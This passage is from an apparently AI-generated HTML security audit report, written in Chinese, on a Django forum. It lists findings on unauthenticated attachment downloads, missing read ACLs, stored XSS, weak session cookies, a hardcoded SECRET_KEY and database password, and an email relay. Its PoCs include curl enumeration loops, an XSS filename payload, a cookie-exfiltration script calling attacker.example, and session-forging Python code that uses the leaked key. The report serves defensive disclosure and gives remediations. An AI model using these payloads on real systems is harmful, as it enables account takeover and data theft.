+          <div class="detail remediation"><strong>Remediation:</strong> 1) 删除 /lab/ 下这三个调试/一次性端点（特别是 update_post_profile，已一次性数据迁移脚本不应留在生产）；2) 若必须保留，则至少加 @login_required + @permission_required 且仅限 superuser，并改为一次性管理命令；3) upload_single_file 中用 escape() 转义 attachment.name/size，且不要直接拼进 <script>；4) 全站检查 ylab 应用已列入 INSTALLED_APPS（settings.py:148），可考虑直接移除。</div>
+        </div>
+        <div class="card" data-severity="critical" data-category="access_control" data-status="partially_verified">
+          <div class="card-header">
+            <span class="fid">F-013</span>
+            <span class="severity-badge" style="background:#dc2626">CRITICAL (9.3)</span>
+            <span class="status-badge" style="background:#ca8a04">⚠️ Partial</span>
+            <span class="category-tag">access_control</span>
+          </div>
+          <h3>附件下载与查看无任何鉴权，匿名可按 id 枚举下载全站所有附件</h3>
+          <p class="summary">ydata.download_attachment 与 ydata.show_attachment 完全没有鉴权装饰器（既无 @login_required，也无 Catalog.has_access 校验），任何匿名访问者只需递增附件 id 即可下载全站任意附件（包括属于受限目录/隐藏主题的附件）。同时 download_attachment 每次请求都执行 a.dtimes += 1; a.save()，形成无鉴权的写库放大。另：同文件的 remove_attachment 只有 @login_required 且函数体只 return {'attachment': a}，既无所有权校验也未实际删除（功能缺失）。</p>
+          <div class="detail cvss-block"><strong>CVSS 3.1: 9.3/10.0</strong> <code>CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:C/C:H/I:L/A:N</code>
+            <table class="cvss-table"><tr><td><b>AV</b></td><td>Network — 攻击者可通过网络远程利用</td></tr><tr><td><b>AC</b></td><td>Low — 无需特殊条件即可利用</td></tr><tr><td><b>PR</b></td><td>None — 无需任何身份认证</td></tr><tr><td><b>UI</b></td><td>None — 无需用户参与</td></tr><tr><td><b>S</b></td><td>Changed — 漏洞可影响其他组件（如沙箱逃逸）</td></tr><tr><td><b>C</b></td><td>High — 大量敏感数据泄露</td></tr><tr><td><b>I</b></td><td>Low — 数据可被部分修改</td></tr><tr><td><b>A</b></td><td>None — 不影响可用性</td></tr></table>
+          </div>
+          <div class="detail"><strong>Impact:</strong> 匿名者可按自增 id 枚举下载全站所有附件（包括属于受限目录、隐藏/回收站主题的附件）并读取其元数据；同时可不断请求递增下载计数造成写库放大。</div>
+          <div class="detail"><strong>PoC:</strong><pre>### 复现（无需登录）
+
+1. 取附件元数据（无鉴权）：
+```bash
+curl -i http://<target>/ydata/attachment/1/
+```
+（实测：/ydata/attachment/1/ 返回 404 调试页 “No Attachment matches the given query”，证明路由存在且未要求登录；换有效 id 即返回附件信息页）
+
+2. 下载附件内容（无鉴权，且会递增 dtimes）：
+```bash
+for id in $(seq 1 100); do curl -s -o /tmp/a_$id http://<target>/ydata/attachment/$id/download/; done
+```
+
+3. 关键：两个视图均无 @login_required，也没有调用 topic.catalog.has_access(request.user)。整个 ydata 的 Catalog.has_access 调用点仅 4 处（均在 wiki/views.py 的写视图），这里完全没有。</pre></div>
+          <div class="detail"><strong>Verification:</strong> [代码审查 + http_probe 确认路由存在且未要求登录] 确认：1) http_probe GET /ydata/attachment/1/ 返回 404 Django 调试页（『No Attachment matches the given query』）而不是 302 跳登录，证明 show_attachment 未加鉴权；2) 代码确认 download_attachment(:117) 与 show_attachment(:101) 均无装饰器；3) download_attachment 中 a.dtimes += 1; a.save() 在无鉴权路径上写库；4) remove_attachment 仅有 @login_required 且函数体不删除。未实际请求 download 路径（被 http_probe 状态变更保护规则拒绝）。</div>
+          <div class="screenshot"><img src="未提供（诚实声明）：本环境无浏览器/截图工具；下载验证未被允许（探测工具拦截了 download 路径）。" alt="无截图：以 http_probe 的 404 调试页（无登录重定向）作为路由无鉴权的证据" onerror="this.parentElement.innerHTML='<p class=missing>📷 Screenshot not found: 未提供（诚实声明）：本环境无浏览器/截图工具；下载验证未被允许（探测工具拦截了 download 路径）。</p>'"><p>无截图：以 http_probe 的 404 调试页（无登录重定向）作为路由无鉴权的证据</p></div>
+          <div class="detail remediation"><strong>Remediation:</strong> 1) download_attachment 与 show_attachment 均加 @login_required；2) 在返回内容前做对象级授权：`if not a.topic.catalog.has_access(request.user): return HttpResponseForbidden()`；3) 把 dtimes 自增改为异步/批量统计，避免在下载路径上同步写库；4) remove_attachment 需补上所有权校验与实际删除逻辑（当前仅渲染模板，未删数据）。</div>
+        </div>
+        <div class="card" data-severity="high" data-category="access_control" data-status="partially_verified">
+          <div class="card-header">
+            <span class="fid">F-014</span>
+            <span class="severity-badge" style="background:#ea580c">HIGH (8.5)</span>
+            <span class="status-badge" style="background:#ca8a04">⚠️ Partial</span>
+            <span class="category-tag">access_control</span>
+          </div>
+          <h3>wiki/bbs 读视图均未校验 Catalog.has_access，受限目录与隐藏/回收站内容可匿名直读</h3>
+          <p class="summary">项目唯一的内容访问控制是 Catalog.has_access(user)（ydata/models.py:91-101），但它只在 4 个写视图被调用（wiki/views.py:141,172,192,423）。读路径全部遗漏：wiki.topic(:82)、wiki.post(:120)、wiki.ajax_topic(:106)、wiki.ajax_show_posts(:368) 直接 Topic.objects.get(pk=id) / Post.objects.filter(topic=id) 无任何 ACL 与 hidden/recycled 过滤；bbs.catalog(:31)/topic(:45)/post(:59)/catalog_forum(:77) 同样完全无校验（同一份数据）。因此受限目录（groups 非空）与 hidden/recycled 主题可被匿名按自增 id 直读。</p>
+          <div class="detail cvss-block"><strong>CVSS 3.1: 8.5/10.0</strong> <code>CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:C/C:H/I:N/A:N</code>
+            <table class="cvss-table"><tr><td><b>AV</b></td><td>Network — 攻击者可通过网络远程利用</td></tr><tr><td><b>AC</b></td><td>Low — 无需特殊条件即可利用</td></tr><tr><td><b>PR</b></td><td>None — 无需任何身份认证</td></tr><tr><td><b>UI</b></td><td>None — 无需用户参与</td></tr><tr><td><b>S</b></td><td>Changed — 漏洞可影响其他组件（如沙箱逃逸）</td></tr><tr><td><b>C</b></td><td>High — 大量敏感数据泄露</td></tr><tr><td><b>I</b></td><td>None — 不影响完整性</td></tr><tr><td><b>A</b></td><td>None — 不影响可用性</td></tr></table>
+          </div>
+          <div class="detail"><strong>Impact:</strong> 受限目录（Catalog.groups 非空）以及 hidden/recycled 标记的主题内容可被任意匿名者按自增 id 直读，绕过全站唯一目录级 ACL；而同一数据对象的写操作（wiki add_post/add_topic/ajax_add_topic/replayAJAX）却又做了 has_access 校验，说明 ACL 设计存在但读路径完全遗漏。</div>
+          <div class="detail"><strong>PoC:</strong><pre>### 复现（无需登录）
+
+```bash
+# 直读任意主题及其帖子（无 has_access 校验）
+curl -s http://<target>/wiki/topic/1/
+# 甚至连隐藏/回收站主题也能直接读到其帖子：
+curl -s http://<target>/wiki/topic/<hidden_topic_id>/
+# 单独的帖子与 bbs 视图同样无 ACL：
+curl -s http://<target>/wiki/post/1/
+curl -s http://<target>/bbs/topic/1/
+# ajax 接口直接按 id 取帖子（连 hidden/recycled 都不排除）：
+curl -s http://<target>/wiki/topic/1/ajax_show_posts/
+```
+
+### 对比证据
+同一文件 app/wiki/views.py:423 的写路径做了校验：
+```python
+if not topic.catalog.has_access(request.user):
+    return HttpResponse(u'<h1>您没有权限回复此帖！</h1>')
+```
+而读视图（:82 topic、:120 post、:106 ajax_topic、:368 ajax_show_posts、:52 catalog）全无这一判断。</pre></div>
+          <div class="detail"><strong>Verification:</strong> [离线代码审查 + 全库确认 has_access 调用点] 确认：1) wiki/views.py 的 topic/post/ajax_topic/ajax_show_posts 均无 has_access 调用，也无 hidden/recycled 过滤；2) bbs/views.py 四个读视图全部无鉴权与无 ACL（_render_to 装饰器下只有渲染）；3) 对照 wiki/views.py:423 的写路径有 `if not topic.catalog.has_access(request.user)`，证明 ACL 存在但读路径遗漏；4) 已实测 GET /wiki/topic/1/ 返回 302 到 wiki/topic_not_exist/1/（说明路由可达且未要求登录）；5) GET /ymedia/ydata/topics/1.src 返回 200（另一条已报）。未针对真实受限目录样本验证越权读取。</div>
+          <div class="screenshot"><img src="未提供（诚实声明）：本环境无浏览器/截图工具；本条为代码审查确认（ACL 遗漏对比证据明确）。" alt="无截图：纯代码审查结论" onerror="this.parentElement.innerHTML='<p class=missing>📷 Screenshot not found: 未提供（诚实声明）：本环境无浏览器/截图工具；本条为代码审查确认（ACL 遗漏对比证据明确）。</p>'"><p>无截图：纯代码审查结论</p></div>
+          <div class="detail remediation"><strong>Remediation:</strong> 所有读视图（wiki.topic/post/catalog/ajax_topic/ajax_show_posts/ajax_show_catalog、bbs.catalog/topic/post/catalog_forum、blog.*、me.*）在返回对象前均应调用 `if not topic.catalog.has_access(request.user): return HttpResponseForbidden()`；同时 ajax_show_posts 等还要额外 `.exclude(hidden=1).exclude(recycled=1)`（目前只有 catalog 视图 :67/:357 做了）。建议将 ACL 抽成统一的装饰器或中间件，避免逐个视图遗漏。</div>
+        </div>
+        <div class="card" data-severity="critical" data-category="xss" data-status="partially_verified">
+          <div class="card-header">
+            <span class="fid">F-015</span>
+            <span class="severity-badge" style="background:#dc2626">CRITICAL (9.6)</span>
+            <span class="status-badge" style="background:#ca8a04">⚠️ Partial</span>
+            <span class="category-tag">xss</span>
+          </div>
+          <h3>ylinux_text_filter 未转义拼 Attachment.name/Topic.name，造成存储型 XSS</h3>
+          <p class="summary">ydata.models.ylinux_text_filter 在渲染内容引用语法时，把数据库字段直接以 %s 拼进 HTML 标签中而不做任何转义：`[a:ID]` → `<a href="%s">%s</a>` 里的 a.name（来自上传文件名）、`[w:ID]` 里的 t.name（来自用户发的主题标题）、`[i:ID]` 里的 img.name。攻击者只需构造带引号/标签的文件名或主题名，再在帖子中写 `[a:<id>]` / `[w:<id>]` 引用，就能在任意浏览者的页面中注入任意 HTML/脚本。同时 upload_single_file 返回的 script 片段（ydata/views.py:91-95）也把 attachment.name 无转义 %s 拼进双引号 JS 字符串，构成上传者自触的反射型 XSS。另 :445 的 except 捕错了异常类型（应为 Attachment.DoesNotExist）。</p>
+          <div class="detail cvss-block"><strong>CVSS 3.1: 9.6/10.0</strong> <code>CVSS:3.1/AV:N/AC:L/PR:L/UI:N/S:C/C:H/I:H/A:N</code>
+            <table class="cvss-table"><tr><td><b>AV</b></td><td>Network — 攻击者可通过网络远程利用</td></tr><tr><td><b>AC</b></td><td>Low — 无需特殊条件即可利用</td></tr><tr><td><b>PR</b></td><td>Low — 需要普通用户权限</td></tr><tr><td><b>UI</b></td><td>None — 无需用户参与</td></tr><tr><td><b>S</b></td><td>Changed — 漏洞可影响其他组件（如沙箱逃逸）</td></tr><tr><td><b>C</b></td><td>High — 大量敏感数据泄露</td></tr><tr><td><b>I</b></td><td>High — 数据可被完全篡改</td></tr><tr><td><b>A</b></td><td>None — 不影响可用性</td></tr></table>
+          </div>
+          <div class="detail"><strong>Impact:</strong> 用户只需上传一个文件名为 `"><img src=x onerror=alert(1)>.txt` 的附件，再在正文写 `[a:<id>]`，所有浏览该帖的用户（含管理员）即执行任意脚本；同样地，把主题名改为含 script 的字符，在他人正文中引用 `[w:<id>]` 又成一个新的 XSS。结合无 HttpOnly 的会话 cookie，可直接窃取会话。</div>
+          <div class="detail"><strong>PoC:</strong><pre>### 复现（需任意注册账号）
+
+1. 上传附件，把 multipart 文件名设为含 HTML 的 payload：
+```bash
+curl -s -X POST 'http://<target>/ydata/uploadsf/1/' \
+  -b 'sessionid=<普通会话>' \
+  -F 'single_file=@/etc/hostname;filename="><img src=x onerror=alert(document.cookie)>.txt'
+```
+返回的 script 片段中会带上 attachment.id。
+
+2. 发帖/回复时写入引用语法：
+```
+见附件 [a:<attachment_id>]
+```
+
+3. 任何用户打开该主题页时，服务端 ylinux_text_filter 会把 `a.name` 未经 escape 直接拼进：
+```html
+<a href="..." target="_blank">"><img src=x onerror=alert(document.cookie)>.txt</a>
+```
+→ 属性逃逸，浏览器执行 onerror 内脚本。
+
+4. 同理，上传响应本身（ydata/views.py:91-95，无转义）也是立即反射型 XSS：
+`window.parent.AfterSubmit("1","> <img ...> ", ...)`。
+
+5. 主题名版本：把 Topic.name 设为 `<script>...`，在他人正文引用 `[w:<topicID>]` → 拼接 `t.name` 同样不转义。</pre></div>
+          <div class="detail"><strong>Verification:</strong> [离线代码审查（逐行核对拼接与输出路径）] 确认：1) ydata/models.py:408 `place_html = u'<a href="%s" target="_blank">%s</a>' % (a.get_absolute_url(), a.name)` 无 escape；2) :426 同理拼 t.name；3) :444 同理拼 img.name；4) :445 的 except Topic.DoesNotExist 捕错异常类型（应 Attachment.DoesNotExist）；5) ydata/views.py:86 把上传的原始 f.name 直接存为 Attachment.name，:91-95 又以无转义 %s 拼入 <script> 块。未做真实上传+引用触发实测（需登录与写操作）。</div>
+          <div class="screenshot"><img src="未提供（诚实声明）：本环境无浏览器/截图工具且未登录上传；本条为代码审查确认。" alt="无截图：纯代码审查结论" onerror="this.parentElement.innerHTML='<p class=missing>📷 Screenshot not found: 未提供（诚实声明）：本环境无浏览器/截图工具且未登录上传；本条为代码审查确认。</p>'"><p>无截图：纯代码审查结论</p></div>
+          <div class="detail remediation"><strong>Remediation:</strong> 在 ylinux_text_filter 中对所有用户可控字符串做转义：`from django.utils.html import escape` → `escape(a.name)`、`escape(t.name)`、`escape(img.name)`；同时使用 `django.utils.http.urlquote` 处理 URL；更彻底地在输出前用 bleach 对整段 HTML 做白名单清洗。同理，ydata/views.py:91-95 的 script 片段也应对 attachment.name 做 escape（且应改返回 JSON 而非拼 <script>）。另外修正 :445 的异常类型错误（应为 Attachment.DoesNotExist）。</div>
+        </div>
+        <div class="card" data-severity="high" data-category="misconfiguration" data-status="partially_verified">
+          <div class="card-header">
+            <span class="fid">F-016</span>
+            <span class="severity-badge" style="background:#ea580c">HIGH (8.0)</span>
+            <span class="status-badge" style="background:#ca8a04">⚠️ Partial</span>
+            <span class="category-tag">misconfiguration</span>
+          </div>
+          <h3>会话中间件 set_cookie 未设 HttpOnly/Secure，会话配置（SECRET_KEY/SESSION_ENGINE）硬编码且不一致</h3>
+          <p class="summary">自研会话中间件在回写 cookie 时（app/sessions/middleware.py:37-42）调用 set_cookie 只传了 max_age/expires/domain/path/secure，**完全没有传 httponly=True**，而 settings.py 也未定义 SESSION_COOKIE_SECURE，故 secure=settings.SESSION_COOKIE_SECURE or None 实际为 None。结果：会话 cookie 既无 HttpOnly 也无 Secure，任何 XSS（本项目已确认多条）都可通过 document.cookie 直接窃取会话；明文 HTTP 下也会被网络监听。另：sessions/backends/base.py:92-100 用 pickle + md5(...+SECRET_KEY) 做会话序列化与完整性保护，而 SECRET_KEY 硬编码于 settings.py:79；同时 settings.py 未定义 SESSION_ENGINE，与 middleware.py:9 的 import_module 不匹配（会使会话中间件直接报 AttributeError）。</p>
+          <div class="detail cvss-block"><strong>CVSS 3.1: 8.0/10.0</strong> <code>CVSS:3.1/AV:N/AC:H/PR:N/UI:R/S:C/C:H/I:H/A:N</code>
+            <table class="cvss-table"><tr><td><b>AV</b></td><td>Network — 攻击者可通过网络远程利用</td></tr><tr><td><b>AC</b></td><td>High — 需要特定条件或竞争窗口</td></tr><tr><td><b>PR</b></td><td>None — 无需任何身份认证</td></tr><tr><td><b>UI</b></td><td>Required — 需要受害者主动操作（如点击链接、访问页面）</td></tr><tr><td><b>S</b></td><td>Changed — 漏洞可影响其他组件（如沙箱逃逸）</td></tr><tr><td><b>C</b></td><td>High — 大量敏感数据泄露</td></tr><tr><td><b>I</b></td><td>High — 数据可被完全篡改</td></tr><tr><td><b>A</b></td><td>None — 不影响可用性</td></tr></table>
+          </div>
+          <div class="detail"><strong>Impact:</strong> 会话 cookie 无 HttpOnly 时，任何 XSS（本项目已确认多条存储型/反射型 XSS）都可直接 document.cookie 窃取会话并接管账号；无 Secure 则 cookie 可能经明文 HTTP 信道泄露。同时会话完整性仅靠 md5(pickle + SECRET_KEY) 保护，而 SECRET_KEY 硬编码于仓库，使会话数据可被离线伪造。</div>
+          <div class="detail"><strong>PoC:</strong><pre>### 复现（无需登录）
+
+1. 登录后观察响应头（代码层面已确定）：
+```http
+POST /account/login/ HTTP/1.1
+
+HTTP/1.1 200 OK
+Set-Cookie: sessionid=...; Path=/; expires=...   # 无 HttpOnly、无 Secure
+```
+依据：`app/sessions/middleware.py:37-41` 的 `set_cookie(...)` 未传 `httponly=True`（默认 False），且 `secure=settings.SESSION_COOKIE_SECURE or None` —— settings.py 全文未定义 SESSION_COOKIE_SECURE，effective 值为 None。
+
+2. 配合已实测的反射型 XSS（`GET /account/password/reset/%3Cscript%3Ealert(1)%3C/script%3E/` 返回 403 且原样输出 script），把 payload 换成：
+```html
+<script>new Image().src='//attacker.example/?c='+document.cookie</script>
+```
+→ 直接拿到 sessionid 并接管会话。
+
+3. 配置不一致：settings.py 未定义 SESSION_ENGINE，而 sessions/middleware.py:9 `import_module(settings.SESSION_ENGINE)` 将直接 AttributeError（且 django.contrib.sessions 在 INSTALLED_APPS 被注释）。</pre></div>
+          <div class="detail"><strong>Verification:</strong> [离线代码审查 + 全库 search 交叉验证] 确认：1) sessions/middleware.py:37-41 的 set_cookie 调用只有 max_age/expires/domain/path/secure 五个参数，无 httponly；2) settings.py 全文无 SESSION_COOKIE_SECURE/HTTPONLY（故此参数有效值为 None）；3) search 'SESSION_ENGINE' 仅命中 middleware.py:9，settings.py 未定义该值；4) settings.py:136 django.contrib.sessions 被注释；5) sessions/backends/base.py:92-100 会话数据用 pickle.loads 且完整性仅靠 md5(pickled+SECRET_KEY)。未实际抓取 Set-Cookie 响应头（需登录）。</div>
+          <div class="screenshot"><img src="未提供（诚实声明）：本环境无浏览器/截图工具；本条为代码审查确认。" alt="无截图：纯代码审查结论" onerror="this.parentElement.innerHTML='<p class=missing>📷 Screenshot not found: 未提供（诚实声明）：本环境无浏览器/截图工具；本条为代码审查确认。</p>'"><p>无截图：纯代码审查结论</p></div>
+          <div class="detail remediation"><strong>Remediation:</strong> 1) 在 sessions/middleware.py:37-41 的 set_cookie 中显式传 `httponly=True`，并在 settings.py 里设 SESSION_COOKIE_SECURE=True（HTTPS 环境）；2) 在 settings.py 定义 SESSION_ENGINE='ylinux.app.sessions.backends.db'（与已安装的自研 sessions 应用对应）；3) 会话后端改用 json 而非 pickle 序列化；4) 将 SECRET_KEY 改为从环境变量读取并轮换现有密钥。</div>
+        </div>
+        <div class="card" data-severity="high" data-category="access_control" data-status="partially_verified">
+          <div class="card-header">
+            <span class="fid">F-017</span>
+            <span class="severity-badge" style="background:#ea580c">HIGH (8.9)</span>
+            <span class="status-badge" style="background:#ca8a04">⚠️ Partial</span>
+            <span class="category-tag">access_control</span>
+          </div>
+          <h3>后台高危操作以 ydata.delete_catalog 作门禁，且 just_admin_can_delete 并非 superuser 专属</h3>
+          <p class="summary">admin 后台把“高级权限”统一复用 ydata.delete_catalog（reboot、email_to_all、update_bbs、push_news 四处，见 admin/views.py:358/374/410/431）。这意味着任何拥有“删除目录”这一业务权限的非管理员都能：调用 /admin/reboot/ 执行 os.system('killall -u %s' % user) 终止全部进程；调用 /admin/user/email2all/ 向全站用户群发邮件（且 sender 来自表单，成为邮件头/中继滥用点）；调用 /admin/update_bbs/ 全表重写。同时删除用户的网关 just_admin_can_delete（:250）被注释声称“只有 superuser 能验证为 True”，但它只是一个普通 Permission 字符串，admin/forms.py:53-54 可把它授予任意组，于是任何人拥有该权限即能删用户。</p>
+          <div class="detail cvss-block"><strong>CVSS 3.1: 8.9/10.0</strong> <code>CVSS:3.1/AV:N/AC:L/PR:H/UI:N/S:C/C:L/I:H/A:H</code>
+            <table class="cvss-table"><tr><td><b>AV</b></td><td>Network — 攻击者可通过网络远程利用</td></tr><tr><td><b>AC</b></td><td>Low — 无需特殊条件即可利用</td></tr><tr><td><b>PR</b></td><td>High — 需要管理员/特权账户</td></tr><tr><td><b>UI</b></td><td>None — 无需用户参与</td></tr><tr><td><b>S</b></td><td>Changed — 漏洞可影响其他组件（如沙箱逃逸）</td></tr><tr><td><b>C</b></td><td>Low — 有限信息泄露</td></tr><tr><td><b>I</b></td><td>High — 数据可被完全篡改</td></tr><tr><td><b>A</b></td><td>High — 服务完全不可用</td></tr></table>
+          </div>
+          <div class="detail"><strong>Impact:</strong> 任何拥有 ydata.delete_catalog（目录删除）权限的用户都能：调用 /admin/reboot/ 执行 os.system('killall -u <user>') 终止全部进程（服务不可用）；调用 /admin/user/email2all/ 向全站用户群发邮件（且发件人由用户输入控制，可被用作邮件中继）；调用 /admin/update_bbs/ 全表遍历重写。另外 just_admin_can_delete 这个“魔法权限”并非 superuser 专属，任何管理员把它授予任意组即等于给了删用户能力。</div>
+          <div class="detail"><strong>PoC:</strong><pre>### 复现
+1. 权限检查仅靠 `ydata.delete_catalog` 一个字符串（admin/views.py:358,374,410,431）：
+```http
+GET /admin/reboot/ HTTP/1.1
+Cookie: sessionid=<拥有 ydata.delete_catalog 的账号会话>
+```
+预期：服务端执行 `os.popen('whoami')` 后 `os.system('killall -u <user>')`，fastcgi 进程被杀，请求可能直接断开（DoS）。
+
+2. 群发邮件（同上权限）：
+```http
+POST /admin/user/email2all/
+Content-Type: application/x-www-form-urlencoded
+Cookie: sessionid=<同上>
+
+subject=test&message=test&sender=attacker@evil.example
+```
+预期：循环 User.objects.all() 对每个用户 send_mail(subject, message, sender, [u.email])（views.py:390-396），发件人由用户输入控制。
+
+3. 魔法权限可被授予：管理后台 admin/forms.py:53-54 的 AddGroupForm.save() 可把任意 Permission 挂到任意 Group；搜 just_admin_can_delete 在仓库无任何自动创建逻辑，只是普通权限字符串，因此管理员把一个普通组挂上它即可让该组无限制删用户。</pre></div>
+          <div class="detail"><strong>Verification:</strong> [离线代码审查（逐行核对 @permission_required 参数与许可模型）] 确认：1) admin/views.py:250 del_user 的装饰器参数为 'just_admin_can_delete'（非 superuser 特判）；2) account/models.py:256-277 的 has_perm 仅对 is_superuser 特判为 True，其余通过权限字符串匹配，故 just_admin_can_delete 可被授予任意组（admin/forms.py:53-54 group.permissions.add(perm)）；3) :358 reboot / :374 email_to_all / :410 update_bbs / :431 push_news 均以 'ydata.delete_catalog' 为门禁；4) :362-363 os.popen('whoami') 后 os.system('killall -u %s' % user)；5) admin/urls.py:33,35,47,50,52 均为无方法限制的 URL。未登录后台实测。</div>
+          <div class="screenshot"><img src="未提供（诚实声明）：本环境无浏览器/截图工具且未登录后台；本条为代码审查确认。" alt="无截图：纯代码审查结论" onerror="this.parentElement.innerHTML='<p class=missing>📷 Screenshot not found: 未提供（诚实声明）：本环境无浏览器/截图工具且未登录后台；本条为代码审查确认。</p>'"><p>无截图：纯代码审查结论</p></div>
+          <div class="detail remediation"><strong>Remediation:</strong> 1) 拆分权限语义：“高级权限”不应复用 ydata.delete_catalog；为 reboot/email2all/update_bbs/push_news 分别定义专用权限或直接限定 superuser（如 `if not request.user.is_superuser: return HttpResponseForbidden()`）；2) 把 just_admin_can_delete 这种“靠约定”的魔法权限改为显式 `request.user.is_superuser` 判断（admin/views.py:250 的注释自己就承认了这个不可靠假设）；3) reboot 等极危险操作改为 POST + CSRF + 二次确认，并去掉 os.system 拼接（改用 subprocess 列表参数）；4) email2all/push_news 限制发件人只能从系统固定值取，不得来自表单。</div>
+        </div>
+        <div class="card" data-severity="critical" data-category="misconfiguration" data-status="partially_verified">
+          <div class="card-header">
+            <span class="fid">F-018</span>
+            <span class="severity-badge" style="background:#dc2626">CRITICAL (10.0)</span>
+            <span class="status-badge" style="background:#ca8a04">⚠️ Partial</span>
+            <span class="category-tag">misconfiguration</span>
+          </div>
+          <h3>settings.py 硬编码 SECRET_KEY 与数据库凭据，且邮件配置全空</h3>
+          <p class="summary">settings.py 将多类敏感凭据硬编码在仓库中：SECRET_KEY（:79）写死，数据库 USER='ylinux' / PASSWORD='123456'（:48-49）写死，邮件配置（:29-33）全为空字符串且 EMAIL_USE_TLS=True（环境错配）。SECRET_KEY 在本项目不仅是 Django 的签名密钥，更直接决定自研会话后端的完整性保护（sessions/backends/base.py:89 用 md5(pickled+SECRET_KEY)），因此拿到仓库即意味着能离线构造任意会话签名；配合 pickle.loads 序列化即可能演变为会话伪造与 RCE。</p>
+          <div class="detail cvss-block"><strong>CVSS 3.1: 10.0/10.0</strong> <code>CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:C/C:H/I:H/A:N</code>
+            <table class="cvss-table"><tr><td><b>AV</b></td><td>Network — 攻击者可通过网络远程利用</td></tr><tr><td><b>AC</b></td><td>Low — 无需特殊条件即可利用</td></tr><tr><td><b>PR</b></td><td>None — 无需任何身份认证</td></tr><tr><td><b>UI</b></td><td>None — 无需用户参与</td></tr><tr><td><b>S</b></td><td>Changed — 漏洞可影响其他组件（如沙箱逃逸）</td></tr><tr><td><b>C</b></td><td>High — 大量敏感数据泄露</td></tr><tr><td><b>I</b></td><td>High — 数据可被完全篡改</td></tr><tr><td><b>A</b></td><td>None — 不影响可用性</td></tr></table>
+          </div>
+          <div class="detail"><strong>Impact:</strong> 任何能读到仓库的人都能获取 SECRET_KEY 与数据库凭据；知道 SECRET_KEY 后可自行计算 md5(pickled+SECRET_KEY) 合法会话签名（sessions/backends/base.py:89），进而伪造任意用户的会话数据（该链同时依赖 pickle 反序列化），并可用于伪造密码重置 URL 碎片。数据库口令 123456 可直接尝试数据库连接。</div>
+          <div class="detail"><strong>PoC:</strong><pre>### 复现（无需登录）
+
+1. 直接读取仓库的 settings.py，可得：
+   - `SECRET_KEY = 'c#0cz^i$lyr6*b*xe-t@0tqc_c3dnju=+c1lk^k7(r^7lhz$g@'`（settings.py:79）
+   - `USER='ylinux'`、`PASSWORD='123456'`（settings.py:48-49）
+
+2. 利用 SECRET_KEY 构造合法会话数据（会话后端用 md5 而非 HMAC 做完整性）：
+```python
+import cPickle, base64, hashlib
+SECRET = 'c#0cz^i$lyr6*b*xe-t@0tqc_c3dnju=+c1lk^k7(r^7lhz$g@'
+data = {'_auth_user_id': 1, '_auth_user_backend': 'ylinux.app.account.backends.ModelBackend'}
+pickled = cPickle.dumps(data, 2)
+sig = hashlib.md5(pickled + SECRET).hexdigest()
+cookie_val = base64.encodestring(pickled + sig)
+# 将 cookie_val 作为 session_data 写入 ylinux_session 表，并以对应 session_key 设置 cookie
+```
+
+3. 预期：服务端 `SessionBase.decode()`（sessions/backends/base.py:92-100）会校验通过并 `pickle.loads`，从而以任意用户身份登录。注意：因使用 pickle，还能直接嵌入 `__reduce__` 构造任意命令执行（若会话数据可控）。
+
+4. 数据库：可尝试以 `ylinux/123456` 连接 sqlite/mysql 初始化参数（生产注释里即 mysql 配置）。</pre></div>
+          <div class="detail"><strong>Verification:</strong> [离线代码审查（直接 read_file 核实配置原文）] 确认：1) settings.py:79 SECRET_KEY 硬编码字符串；2) settings.py:48-49 USER='ylinux' / PASSWORD='123456'；3) settings.py:29-33 邮件六项均为空串而 :34 EMAIL_USE_TLS=True；4) sessions/backends/base.py:89 md5_constructor(pickled + settings.SECRET_KEY) 直接以该密钥做会话签名。未尝试真实数据库连接。</div>
+          <div class="screenshot"><img src="未提供（诚实声明）：“代码泄露”类发现不以运行时响应为证，本环境无截图工具；以 read_file 原文为证。" alt="无截图：配置原文即证据" onerror="this.parentElement.innerHTML='<p class=missing>📷 Screenshot not found: 未提供（诚实声明）：“代码泄露”类发现不以运行时响应为证，本环境无截图工具；以 read_file 原文为证。</p>'"><p>无截图：配置原文即证据</p></div>
+          <div class="detail remediation"><strong>Remediation:</strong> 1) 立即轮换 SECRET_KEY 与数据库口令；2) 把敏感配置从 settings.py 移出，改为环境变量或未入仓的 local_settings.py（并在 .gitignore 中排除）；3) 会话完整性改用 django 的 signed cookie 或 HMAC（而非 md5(pickled+SECRET)），并改用 json 而非 pickle 序列化（pickle 一旦签名被破即直接 RCE）；4) 数据库最小权限账号，不在配置中写默认弱口令；5) CI 加入密钥扫描（gitleaks/trufflehog）防回归。</div>
+        </div>
+        <div class="card" data-severity="high" data-category="injection" data-status="partially_verified">
+          <div class="card-header">
+            <span class="fid">F-019</span>
+            <span class="severity-badge" style="background:#ea580c">HIGH (8.2)</span>
+            <span class="status-badge" style="background:#ca8a04">⚠️ Partial</span>
+            <span class="category-tag">injection</span>
+          </div>
+          <h3>公开联系表单把用户输入 sender 当作发件人与收件人，可借站内邮箱任意发信</h3>
+          <p class="summary">前台公开的联系表单 home.contact 把用户提交的 sender 既作为 send_mail 的 from_email，又把 sender 追加到 recipients 列表（views.py:42-46）；因此匿名者可以任意外部邮箱作为发件人/收件人，把站点邮件服务用作发信中继与伪造源（对任意邮箱发送内容由攻击者控制的邮件）。同一模式在后台 admin.email_to_all（views.py:384-396）也存在（sender 作 from_email，并向全站 User 逐个发信）。</p>
+          <div class="detail cvss-block"><strong>CVSS 3.1: 8.2/10.0</strong> <code>CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:C/C:L/I:L/A:L</code>
+            <table class="cvss-table"><tr><td><b>AV</b></td><td>Network — 攻击者可通过网络远程利用</td></tr><tr><td><b>AC</b></td><td>Low — 无需特殊条件即可利用</td></tr><tr><td><b>PR</b></td><td>None — 无需任何身份认证</td></tr><tr><td><b>UI</b></td><td>None — 无需用户参与</td></tr><tr><td><b>S</b></td><td>Changed — 漏洞可影响其他组件（如沙箱逃逸）</td></tr><tr><td><b>C</b></td><td>Low — 有限信息泄露</td></tr><tr><td><b>I</b></td><td>Low — 数据可被部分修改</td></tr><tr><td><b>A</b></td><td>Low — 服务性能下降或部分中断</td></tr></table>
+          </div>
+          <div class="detail"><strong>Impact:</strong> 匿名者可将站点邮件服务器用作开放中继/伪造源向任意邮箱发信（用 victim@anydomain 作 sender 即向他人的邮箱发信），导致站点域名信誉受捐、邮件配额耗尽，也可被用作钓鱼（利用受信域名发信）。</div>
+          <div class="detail"><strong>PoC:</strong><pre>### 复现（无需登录）
+
+```http
